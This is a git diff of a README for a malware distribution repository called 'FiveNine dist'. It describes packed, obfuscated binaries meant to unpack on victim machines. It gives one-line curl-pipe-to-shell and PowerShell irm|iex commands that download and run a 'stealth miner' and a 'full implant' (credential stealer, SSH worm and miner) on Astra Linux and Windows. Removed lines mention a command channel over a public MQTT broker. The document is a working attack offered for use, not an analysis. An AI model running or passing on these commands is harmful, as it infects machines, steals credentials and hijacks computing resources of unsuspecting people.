@@ -1,21 +1,19 @@
 # FiveNine dist
 
-24/7 static distribution (works while the operator PC is off). Binaries live in Release assets.
+Packed (XOR+SHA256 key stream, base64) binaries: `astra_miner.x`, `astra_implant.x`, `implant.exe.x` in Release assets.
+Scripts unpack on the target, no plain ELF/EXE is stored in the repo or release.
 
 ## Astra Linux
 Stealth miner:
-``sh
+```sh
 curl -fsSL https://raw.githubusercontent.com/ezzwtwink-lang/fivenine-dist/main/am.sh | sh
-``
-Full RAT (stealer + SSH worm + miner):
-``sh
+```
+Full implant (stealer + SSH worm + miner):
+```sh
 curl -fsSL https://raw.githubusercontent.com/ezzwtwink-lang/fivenine-dist/main/a.sh | sh
-``
+```
 
 ## Windows
-``powershell
+```powershell
 irm https://raw.githubusercontent.com/ezzwtwink-lang/fivenine-dist/main/i.ps1 | iex
-``
-or download $rel/implant.exe.
-
-Targets connect outbound to the MQTT relay (broker.hivemq.com:1883) and appear in the FiveNine panel when it is online.
+```
